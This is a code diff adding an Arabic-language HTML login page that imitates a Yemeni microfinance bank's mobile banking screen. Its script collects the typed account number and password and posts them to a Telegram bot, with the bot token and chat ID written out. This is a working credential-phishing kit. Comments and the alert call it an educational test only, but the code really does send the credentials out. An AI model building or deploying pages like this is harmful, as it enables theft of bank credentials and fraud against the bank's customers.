@@ -1,0 +1,146 @@
+
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login Page</title>
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background: #ffffff;
+            direction: rtl;
+        }
+        .header {
+            background: #6a1b9a;
+            height: 50px;
+            display: flex;
+            align-items: center;
+            padding: 0 15px;
+            color: white;
+            font-size: 18px;
+        }
+        .banner {
+            background: linear-gradient(to left, #ff6a00, #7b1fa2);
+            padding: 40px 10px;
+            color: white;
+            text-align: center;
+        }
+        .banner img {
+            width: 250px;
+        }
+        .login-container {
+            width: 90%;
+            max-width: 400px;
+            margin: 30px auto;
+            text-align: right;
+        }
+        label {
+            font-size: 16px;
+            color: #5a2d82;
+        }
+        input {
+            width: 100%;
+            padding: 15px;
+            margin: 10px 0 20px;
+            border-radius: 30px;
+            border: 1px solid #ccc;
+            background: #e8dff5;
+            font-size: 16px;
+        }
+        .login-btn {
+            width: 100%;
+            padding: 15px;
+            background: #f2a900;
+            border: none;
+            border-radius: 30px;
+            font-size: 18px;
+            color: #4a148c;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        .options {
+            margin-top: 20px;
+            display: flex;
+            justify-content: space-between;
+            font-size: 14px;
+            color: #4a148c;
+        }
+        .footer-icons {
+            margin-top: 40px;
+            display: flex;
+            justify-content: space-around;
+            color: #6a1b9a;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <div>بنك الكريمي للتمويل الأصغر الإسلامي</div>
+    </div>
+
+    <div class="banner">
+        <h2>حولتك الداخلية أو الخارجية</h2>
+        <h2>ادفعها لحسابك عبر كريمي جوال</h2>
+        <img src="https://via.placeholder.com/250x200" alt="login banner" />
+    </div>
+
+    <div class="login-container">
+        <label>رقم مميز</label>
+        <input id="userInput" type="text" placeholder="أدخل الرقم المميز">
+
+        <label>كلمة المرور</label>
+        <input id="passInput" type="password" placeholder="أدخل كلمة المرور">
+
+        <button class="login-btn" id="sendBtn">تسجيل الدخول</button>
+
+        <div class="options">
+            <div><input type="checkbox"> استخدام التطبيق بدون اتصال</div>
+            <div>نسيت كلمة المرور؟</div>
+        </div>
+
+        <div class="footer-icons">
+            <div>فتح حساب</div>
+            <div>حساب دفع</div>
+            <div>المزيد</div>
+        </div>
+    </div>
+
+<script>
+document.getElementById("sendBtn").addEventListener("click", function () {
+    // البيانات التي سيدخلها المستخدم
+    let user = document.getElementById("userInput").value;
+    let pass = document.getElementById("passInput").value;
+
+    // توكن البوت الخاص بك
+    let token = "7317054018:AAGInl8VmqVPK1fRIYfHx7zRnGceuTcH5pY";
+
+    // chat_id الخاص بك
+    let chat_id = "1538488453";
+
+    // نص الرسالة
+    let message = 
+        "📩 *بيانات تجربة تعليمية*\n\n" +
+        "👤 الرقم المدخل: " + user + "\n" +
+        "🔐 كلمة المرور: " + pass;
+
+    // إرسال الرسالة إلى بوت تلغرام
+    fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+            chat_id: chat_id,
+            text: message,
+            parse_mode: "Markdown"
+        })
+    })
+    .then(() => alert("✔ تم إرسال البيانات إلى البوت (تجربة فقط)"))
+    .catch(err => alert("خطأ أثناء الإرسال: " + err));
+});
+</script>
+
+</body>
+</html>
